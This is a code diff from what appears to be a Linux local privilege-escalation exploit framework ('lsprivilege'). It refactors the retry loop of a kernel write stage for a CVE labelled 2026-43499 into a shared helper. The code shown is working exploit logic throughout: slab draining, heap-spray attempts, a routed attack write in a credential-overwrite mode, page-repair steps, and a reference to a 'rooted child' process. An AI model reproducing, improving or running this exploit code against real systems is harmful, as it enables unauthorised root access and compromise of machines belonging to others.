@@ -11,6 +11,8 @@
 
 #include "session/backend/cve_2026_43499_backend.hpp"
 
+#include "session/backend/retry_stage.hpp"
+
 #include "attack/ops.hpp"
 #include "common.h"
 #include "kernel/target.h"
@@ -56,38 +58,39 @@ namespace lsprivilege::session::backend {
                 return false;
             }
 
-            const auto request = memory::WriteRequest::make(target, static_cast<memory::WriteMode>(mode), leaf != 0);
-
-            for (uint32_t attempt = 1; attempt <= attempts; attempt++) {
-                pr_info("%s attempt %u/%u\n", stage, attempt, attempts);
-
-                /* the previous attempt's write can land after its verify read; check
-                 * before paying for another heap spray */
-                if (attempt > 1 && verify(context)) {
+            const auto request = memory::WriteRequest::make(
+                    target, static_cast<memory::WriteMode>(mode), leaf != 0);
+            const RetryPolicy policy{
+                .attempts = attempts,
+                .settle_usec = settle_usec,
+                .write_backoff_usec = 100000,
+                .verify_backoff_usec = 50000,
+                .pre_verify = true,
+                .failure_reason = "route failed",
+            };
+            return retry_stage(
+                policy, stage,
+                [&](uint32_t attempt) {
+                    if (attempt == 1) attack::slab_drain();
+                    if (static_cast<memory::WriteMode>(mode) ==
+                            memory::WriteMode::Credential &&
+                        !M::w2_fast_repair_prebuild(session)) {
+                        return false;
+                    }
+                    const Status routed = Cve2026_43499Policy::template attack_write<M>(
+                            session, request, stage);
+                    if (!routed) {
+                        support::discard_prebuilt_page();
+                        return false;
+                    }
+                    if (static_cast<memory::WriteMode>(mode) ==
+                            memory::WriteMode::Credential &&
+                        !M::w2_fast_repair_activate(session)) {
+                        return false;
+                    }
                     return true;
-                }
-                if (attempt == 1) {
-                    attack::slab_drain();
-                }
-                if (static_cast<memory::WriteMode>(mode) == memory::WriteMode::Credential) {
-                    if (!M::w2_fast_repair_prebuild(session)) return false;
-                }
-                Status routed = Cve2026_43499Policy::template attack_write<M>(session, request, stage);
-                if (!routed) {
-                    support::discard_prebuilt_page();
-                    pr_warning("%s attempt %u route failed; backing off\n", stage, attempt);
-                    usleep(100000);
-                    continue;
-                }
-                if (static_cast<memory::WriteMode>(mode) == memory::WriteMode::Credential) {
-                    if (!M::w2_fast_repair_activate(session)) return false;
-                }
-                if (settle_usec) usleep(settle_usec);
-                if (verify(context)) return true;
-                usleep(50000);
-            }
-            /* the last write can land after its verify read */
-            return verify(context) != 0;
+                },
+                [&] { return verify(context) != 0; });
         }
 
         /* W3 chain retry: park the previous rooted child on its command pipe so the
